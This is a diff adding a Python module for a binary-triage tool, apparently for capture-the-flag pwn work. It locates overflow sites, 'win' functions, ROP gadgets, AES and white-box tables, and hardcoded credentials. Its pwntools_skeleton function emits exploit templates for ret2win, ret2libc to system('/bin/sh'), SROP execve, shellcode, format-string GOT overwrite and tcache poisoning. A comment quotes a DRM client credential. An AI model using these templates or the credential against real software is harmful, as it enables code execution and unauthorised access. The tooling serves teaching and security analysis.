@@ -1,0 +1,487 @@
+from __future__ import annotations
+
+import logging
+import re
+
+from .knowledge import AES_INV_SBOX, AES_SBOX, AUTH_KEYWORDS, CREDENTIAL_PATTERN, VALID_TTABLE_WORDS
+
+log = logging.getLogger("triage-web")
+
+
+def build_string_map(loader, insns: list) -> dict:
+    rodata = next(
+        (s for s in loader.get_sections() if "rodata" in s["name"].lower() or "rdata" in s["name"].lower()),
+        None,
+    )
+    if not rodata:
+        return {}
+    start = rodata["vaddr"]
+    end = start + rodata["size"]
+    string_map: dict[int, str] = {}
+    seen: set[int] = set()
+    for insn in insns:
+        for tok in insn["op_str"].split(","):
+            tok = tok.strip()
+            if not tok.startswith("0x"):
+                continue
+            try:
+                val = int(tok, 16)
+            except ValueError:
+                continue
+            if not (start <= val < end) or val in seen:
+                continue
+            seen.add(val)
+            data = loader.read_vaddr(val, 64)
+            if not data:
+                continue
+            s = data.split(b"\x00", 1)[0]
+            if s and all(32 <= b < 127 or b in (9, 10, 13) for b in s):
+                string_map[val] = repr(s.decode("ascii", errors="replace"))
+    return string_map
+
+
+def build_known_calls(loader) -> dict:
+    known: dict[int, str] = {}
+    for imp in loader.get_imports():
+        addr = imp.get("address", 0)
+        if addr:
+            known[addr] = imp["name"]
+    for name, addr in loader.get_functions():
+        known[addr] = name
+    return known
+
+
+def section_for_offset(loader, off: int) -> tuple[str, int | None]:
+    for s in loader.get_sections():
+        so = s.get("offset", -1)
+        sz = s.get("size", 0)
+        if so is not None and so >= 0 and so <= off < so + sz:
+            return s["name"], s["vaddr"] + (off - so)
+    return "", None
+
+
+CODE_GEN = {
+    "gets": "gets(buf)",
+    "fgets": "fgets(buf, n, stdin)",
+    "strcpy": "strcpy(dst, src)",
+    "strcat": "strcat(dst, src)",
+    "scanf": 'scanf("%s", buf)',
+    "sprintf": "sprintf(buf, fmt, ...)",
+    "printf": "printf(user_input)",
+    "fprintf": "fprintf(f, user_input)",
+    "snprintf": "snprintf(buf, n, user_input)",
+    "malloc": "malloc(n)",
+    "free": "free(ptr)",
+    "system": "system(cmd)",
+    "execve": "execve(path, argv, envp)",
+    "memcpy": "memcpy(dst, src, n)",
+    "read": "read(fd, buf, n)",
+    "strtol": "strtol(s, NULL, base)",
+}
+
+VULN_BOF = {"gets", "scanf", "sprintf", "vsprintf", "strcpy", "strcat", "read", "fread", "fgets"}
+VULN_FMT = {"printf", "fprintf", "sprintf", "snprintf", "vprintf", "vfprintf", "vsprintf", "vsnprintf", "syslog"}
+_WIN_NAME_RE = re.compile(
+    r"\b(win|winner|pwn|pwnme|get[_]?flag|print[_]?flag|read[_]?flag|cat[_]?flag|"
+    r"give[_]?shell|get[_]?shell|spawn[_]?shell|shell|backdoor|secret|magic|admin|"
+    r"debug|success|target|flag|bingo|not_?called|unreachable|hidden)\b",
+    re.I,
+)
+
+
+def code_example(imp_name: str) -> str:
+    return CODE_GEN.get(imp_name, f"{imp_name}(...)")
+
+
+def find_win_functions(loader) -> list:
+    return [
+        {"name": name, "address": hex(addr), "reason": "name matches CTF win/backdoor pattern"}
+        for name, addr in loader.get_functions()
+        if has_win_name(name)
+    ]
+
+
+def has_win_name(name) -> bool:
+    return bool(_WIN_NAME_RE.search(name or ""))
+
+
+def find_binsh(loader) -> dict | None:
+    raw = bytes(loader._raw)
+    for needle in (b"/bin/sh\x00", b"/bin/bash\x00", b"sh\x00"):
+        off = raw.find(needle)
+        if off == -1:
+            continue
+        for s in loader.get_sections():
+            so = s.get("offset", -1)
+            if so >= 0 and so <= off < so + s.get("size", 0):
+                return {
+                    "string": needle.rstrip(b"\x00").decode(),
+                    "vaddr": hex(s["vaddr"] + (off - so)),
+                    "offset": hex(off),
+                }
+        return {"string": needle.rstrip(b"\x00").decode(), "vaddr": "", "offset": hex(off)}
+    return None
+
+
+_GADGET_CLASSES = (
+    ("pop rdi; ret", "pop_rdi"),
+    ("pop rsi; ret", "pop_rsi"),
+    ("pop rdx; ret", "pop_rdx"),
+    ("pop rax; ret", "pop_rax"),
+    ("syscall", "syscall"),
+    ("leave; ret", "leave_ret"),
+    ("ret", "ret"),
+    ("int 0x80", "int_80"),
+)
+
+
+def scan_gadgets(rop) -> dict:
+    found: dict[str, str] = {}
+    if rop is None:
+        return found
+    try:
+        if not getattr(rop, "_scanned", False):
+            rop.scan()
+        for label, cls in _GADGET_CLASSES:
+            hits = rop.search(semantic_cls=cls)
+            if hits:
+                found[label] = hits[0]["addr"]
+    except Exception as e:  # pragma: no cover - defensive
+        log.debug("gadget scan failed: %s", e)
+    return found
+
+
+def overflow_sites(loader, disasm, known_calls, is64: bool) -> list:
+    sites = []
+    funcs = sorted(loader.get_functions(), key=lambda t: t[1])
+    word = 8 if is64 else 4
+    for idx, (name, addr) in enumerate(funcs):
+        end = funcs[idx + 1][1] if idx + 1 < len(funcs) else addr + 512
+        size = min(max(end - addr, 16), 4096)
+        data = loader.read_vaddr(addr, size)
+        if not data:
+            continue
+        try:
+            an = disasm.analyze_function(data, addr, known_calls)
+        except Exception as e:
+            log.debug("overflow scan: analyze_function(0x%x) failed: %s", addr, e)
+            continue
+        unsafe = sorted({(c.get("name") or "").split("@")[0] for c in an.get("calls", [])} & VULN_BOF)
+        if not unsafe:
+            continue
+        frame = an.get("stack_frame", 0) or 0
+        buf_off = 0
+        for v in an.get("stack_vars", []):
+            used = {(f or "").split("@")[0] for f in v.get("used_by_funcs", [])}
+            if used & VULN_BOF:
+                buf_off = max(buf_off, abs(v.get("offset", 0)))
+        est = (buf_off + word) if buf_off else (frame + word)
+        sites.append(
+            {
+                "function": name,
+                "address": hex(addr),
+                "unsafe_calls": unsafe,
+                "stack_frame": frame,
+                "buffer_offset": buf_off,
+                "est_offset_to_ret": est,
+                "note": "estimate, confirm with a De Bruijn or cyclic pattern",
+            }
+        )
+    return sites
+
+
+def pwntools_skeleton(kind: str, ctx: dict) -> str:
+    fn = ctx.get("filename") or "chall"
+    off = ctx.get("offset", "OFFSET")
+    if kind == "ret2win":
+        return (
+            "from pwn import *\n"
+            f"elf = context.binary = ELF('./{fn}')\n"
+            "io = process(elf.path)   # or: remote(HOST, PORT)\n"
+            f"payload  = b'A' * {off}\n"
+            "payload += p64(elf.sym['%s'])   # ret slide if the win fn misaligns the stack\n"
+            "io.sendline(payload)\n"
+            "io.interactive()\n" % ctx.get("win", "win")
+        )
+    if kind == "ret2libc":
+        return (
+            "from pwn import *\n"
+            f"elf  = context.binary = ELF('./{fn}')\n"
+            "libc = elf.libc            # or ELF('./libc.so.6')\n"
+            "io = process(elf.path)\n"
+            "rop = ROP(elf)\n"
+            f"pad = b'A' * {off}\n"
+            "# 1) leak a libc addr (puts@got via puts@plt), return to main\n"
+            "rop.raw(rop.find_gadget(['ret']))   # stack align\n"
+            "rop.puts(elf.got['puts']); rop.main()\n"
+            "io.sendline(pad + rop.chain())\n"
+            "leak = u64(io.recvline().strip().ljust(8, b'\\x00'))\n"
+            "libc.address = leak - libc.sym['puts']\n"
+            "# 2) second overflow: system('/bin/sh')\n"
+            "rop2 = ROP(libc)\n"
+            "rop2.raw(rop2.find_gadget(['ret']))\n"
+            "rop2.system(next(libc.search(b'/bin/sh\\x00')))\n"
+            "io.sendline(pad + rop2.chain())\n"
+            "io.interactive()\n"
+        )
+    if kind in ("srop", "syscall_rop"):
+        return (
+            "from pwn import *\n"
+            f"elf = context.binary = ELF('./{fn}')\n"
+            "io = process(elf.path)\n"
+            "rop = ROP(elf)\n"
+            "binsh = %s   # writable region you control, or an existing /bin/sh\n"
+            f"pad = b'A' * {off}\n"
+            "rop.raw(rop.rdi.address); rop.raw(binsh)\n"
+            "rop.raw(rop.rsi.address); rop.raw(0)\n"
+            "rop.raw(rop.rdx.address); rop.raw(0)\n"
+            "rop.raw(rop.rax.address); rop.raw(59)   # __NR_execve\n"
+            "rop.raw(SYSCALL_GADGET)\n"
+            "io.sendline(pad + rop.chain())\n"
+            "io.interactive()\n" % ctx.get("binsh", "0x0")
+        )
+    if kind == "shellcode":
+        return (
+            "from pwn import *\n"
+            f"elf = context.binary = ELF('./{fn}')\n"
+            "io = process(elf.path)\n"
+            "sc = asm(shellcraft.sh())\n"
+            f"pad = b'A' * {off}\n"
+            "buf = STACK_ADDR   # leak or known; NX is OFF so stack is executable\n"
+            "io.sendline(sc.ljust(%s, b'\\x90') + pad[len(sc):] + p64(buf))\n" % off + "io.interactive()\n"
+        )
+    if kind == "fmt":
+        return (
+            "from pwn import *\n"
+            f"elf = context.binary = ELF('./{fn}')\n"
+            "io = process(elf.path)\n"
+            "# find your arg offset: send '%p ' * 20 and count to your marker\n"
+            "OFF = 6\n"
+            "payload = fmtstr_payload(OFF, {elf.got['printf']: elf.plt['system']})\n"
+            "io.sendline(payload)\n"
+            "io.interactive()\n"
+        )
+    if kind == "heap":
+        return (
+            "from pwn import *\n"
+            f"elf = context.binary = ELF('./{fn}')\n"
+            "libc = elf.libc\n"
+            "io = process(elf.path)\n"
+            "# tcache poisoning (glibc < 2.32, no key/mangling):\n"
+            "#  1. malloc(A); malloc(B)\n"
+            "#  2. free(A); free(B)                 # B->fd = A\n"
+            "#  3. edit(B, p64(TARGET))             # tcache->next = TARGET\n"
+            "#  4. malloc(sz); malloc(sz) -> TARGET # arbitrary write\n"
+            "# common TARGETs: __free_hook (-> system), __malloc_hook, a saved return addr,\n"
+            "# a GOT entry (partial RELRO), or the stdout FILE for FSOP.\n"
+        )
+    return ""
+
+
+# ---------------------------------------------------------------------------
+# Crypto-table recognition: AES S-box / T-table scan over the
+# data sections, plus the hardcoded-credential heuristic. Pure stdlib, bounded
+# scans, honest degradation: no tables -> no rows.
+# Motivating case: the SMD "licensetostream" DRM client (white-box AES round
+# tables in .rdata + the credential `mediterranea-2026-client-v1:3338`).
+# ---------------------------------------------------------------------------
+
+_MAX_SECTION_SCAN = 4 * 1024 * 1024  # bytes of one data section to scan (caps discipline)
+_TTABLE_SIZE = 1024  # 256 entries x 4 bytes
+_TTABLE_STRIDE = 4  # u32 tables are at least 4-byte aligned
+_TTABLE_MIN_DISTINCT_WORDS = 250  # a real T-table is near-bijective; rejects zero-filled padding
+_WHITEBOX_MIN_TABLES = 10  # plain T-table AES ships <= 8 (Te0-3 + Td0-3); >= 10 = white-box
+_MAX_SBOX_HITS = 8  # report cap per exact constant (precision over recall)
+_CRED_WINDOW = 128  # bytes around a credential hit to look for auth vocabulary
+_MAX_CRED_MATCHES = 64  # pattern hits examined per section (bounded scan)
+_MAX_CREDENTIALS = 5  # ranked-row cap
+
+
+def _data_sections(loader) -> list[dict]:
+    """Data-bearing sections (.data/.rdata/.rodata and equivalents), in load order."""
+    return [
+        s
+        for s in loader.get_sections()
+        if "data" in s.get("name", "").lower() and s.get("offset", -1) >= 0 and s.get("size", 0) > 0
+    ]
+
+
+def _section_bytes(loader, sec: dict) -> bytes:
+    """File bytes of *sec*, capped at _MAX_SECTION_SCAN to keep scans bounded."""
+    return bytes(loader._raw[sec["offset"] : sec["offset"] + min(sec["size"], _MAX_SECTION_SCAN)])
+
+
+def _find_all(data: bytes, needle: bytes, limit: int) -> list[int]:
+    """Offsets of the first *limit* occurrences of *needle* in *data*."""
+    hits: list[int] = []
+    start = 0
+    while len(hits) < limit:
+        idx = data.find(needle, start)
+        if idx < 0:
+            break
+        hits.append(idx)
+        start = idx + 1
+    return hits
+
+
+def _is_ttable_block(block: bytes) -> bool:
+    """True if every u32 in *block* is a structurally valid T-table word and
+    the table is near-bijective (rejects zero-filled padding: the all-zero
+    word IS a valid T-table word, so distinctness is the real gate)."""
+    sampled = [block[j : j + _TTABLE_STRIDE] for j in range(0, _TTABLE_SIZE, 64)]
+    if len(set(sampled)) != len(sampled) or any(w not in VALID_TTABLE_WORDS for w in sampled):
+        return False  # cheap 16-word pass rejects padding before the full scan
+    words = {block[j : j + _TTABLE_STRIDE] for j in range(0, _TTABLE_SIZE, _TTABLE_STRIDE)}
+    return len(words) >= _TTABLE_MIN_DISTINCT_WORDS and all(w in VALID_TTABLE_WORDS for w in words)
+
+
+def _scan_ttables(data: bytes) -> list[int]:
+    """Offsets of distinct 1KB T-table blocks in *data* (4-byte aligned).
+
+    Bounded by _MAX_SECTION_SCAN: at most 4096 distinct tables can exist in a
+    capped section, and each hit skips the full _TTABLE_SIZE before resuming.
+    """
+    hits: list[int] = []
+    seen: set[bytes] = set()
+    limit = len(data) - _TTABLE_SIZE
+    i = 0
+    while i <= limit:
+        if data[i : i + _TTABLE_STRIDE] in VALID_TTABLE_WORDS:
+            block = data[i : i + _TTABLE_SIZE]
+            if block not in seen and _is_ttable_block(block):
+                seen.add(block)
+                hits.append(i)
+                i += _TTABLE_SIZE
+                continue
+        i += _TTABLE_STRIDE
+    return hits
+
+
+def find_crypto_tables(loader) -> list[dict]:
+    """AES constant recognition over data sections.
+
+    Rows: exact AES S-box / inverse S-box constants, a T-table family per
+    section (Te0/Td0-style, any rotation), and - when one section holds at
+    least _WHITEBOX_MIN_TABLES distinct 1KB tables - a white-box AES
+    candidate with pointers to the SideChannelMarvels Phoenix/Dust attacks.
+    Needs only loader.get_sections() + loader._raw.
+    """
+    findings: list[dict] = []
+    for sec in _data_sections(loader):
+        data = _section_bytes(loader, sec)
+        base = sec["vaddr"]
+        for name, needle in (("AES S-box", AES_SBOX), ("AES inverse S-box", AES_INV_SBOX)):
+            for occ in _find_all(data, needle, _MAX_SBOX_HITS):
+                va = hex(base + occ)
+                findings.append(
+                    {
+                        "kind": "crypto_table",
+                        "name": name,
+                        "severity": "LOW",
+                        "address": va,
+                        "section": sec["name"],
+                        "title": f"{name} at {va}",
+                        "detail": (
+                            f"exact 256-byte {name} constant in {sec['name']} - "
+                            "software AES (no AES-NI) is implemented in this binary"
+                        ),
+                    }
+                )
+        tables = _scan_ttables(data)
+        if not tables:
+            continue
+        first = hex(base + tables[0])
+        shape = f"{len(tables)} distinct 1024-byte AES T-table-shaped blocks in {sec['name']}"
+        if len(tables) >= _WHITEBOX_MIN_TABLES:
+            findings.append(
+                {
+                    "kind": "whitebox_aes",
+                    "name": "white-box AES candidate",
+                    "severity": "HIGH",
+                    "address": first,
+                    "section": sec["name"],
+                    "table_count": len(tables),
+                    "title": f"white-box AES candidate: {len(tables)} round tables at {first}",
+                    "detail": (
+                        f"{shape}. A plain T-table AES ships at most 8 tables (Te0-3/Td0-3); "
+                        "10+ distinct tables means the round keys are baked into per-round "
+                        "lookup tables (Chow-style white-box) and the 'secret' key is "
+                        "extractable offline. Known attacks: SideChannelMarvels Phoenix "
+                        "(https://github.com/SideChannelMarvels/Phoenix, differential "
+                        "computation analysis) and Dust "
+                        "(https://github.com/SideChannelMarvels/Dust, impossible-difference "
+                        "analysis)."
+                    ),
+                }
+            )
+        else:
+            findings.append(
+                {
+                    "kind": "ttable_family",
+                    "name": "AES T-tables",
+                    "severity": "LOW",
+                    "address": first,
+                    "section": sec["name"],
+                    "table_count": len(tables),
+                    "title": f"AES T-table family: {len(tables)} tables at {first}",
+                    "detail": f"{shape} (Te0/Td0-style, any rotation) - table-based software AES",
+                }
+            )
+    return findings
+
+
+def find_hardcoded_credentials(loader) -> list[dict]:
+    """Credential-shaped strings near auth vocabulary, ranked, capped.
+
+    Precision over recall: a hit only surfaces when CREDENTIAL_PATTERN matches
+    within _CRED_WINDOW bytes of an AUTH_KEYWORDS string in the same data
+    section. Ranked by distinct-keyword count (then section order, offset) and
+    capped at _MAX_CREDENTIALS rows.
+    """
+    candidates: list[tuple] = []  # (rank, sec_index, offset, sec_name, vaddr, cred, keywords)
+    for idx, sec in enumerate(_data_sections(loader)):
+        data = _section_bytes(loader, sec)
+        matches: list[re.Match] = []
+        for m in CREDENTIAL_PATTERN.finditer(data):
+            matches.append(m)
+            if len(matches) >= _MAX_CRED_MATCHES:
+                break
+        for m in matches:
+            window = data[max(0, m.start() - _CRED_WINDOW) : m.end() + _CRED_WINDOW].lower()
+            keywords = sorted({k.decode() for k in AUTH_KEYWORDS if k in window})
+            if keywords:
+                candidates.append(
+                    (
+                        len(keywords),
+                        idx,
+                        m.start(),
+                        sec["name"],
+                        sec["vaddr"],
+                        m.group(1).decode("ascii"),
+                        keywords,
+                    )
+                )
+    candidates.sort(key=lambda c: (-c[0], c[1], c[2]))
+    rows: list[dict] = []
+    for rank, _idx, offset, sec_name, vaddr, cred, keywords in candidates[:_MAX_CREDENTIALS]:
+        va = hex(vaddr + offset)
+        rows.append(
+            {
+                "kind": "hardcoded_credential",
+                "name": "hardcoded credential",
+                "severity": "HIGH",
+                "address": va,
+                "section": sec_name,
+                "match": cred,
+                "keywords": keywords,
+                "rank": rank,
+                "title": f"hardcoded credential candidate: {cred!r} at {va}",
+                "detail": (
+                    f"credential-shaped string {cred!r} within {_CRED_WINDOW} bytes of auth "
+                    f"vocabulary {keywords} in {sec_name} - client identity/passwords baked "
+                    "into the binary (cf. SMD licensetostream: the flag WAS the hardcoded "
+                    "credential)"
+                ),
+            }
+        )
+    return rows
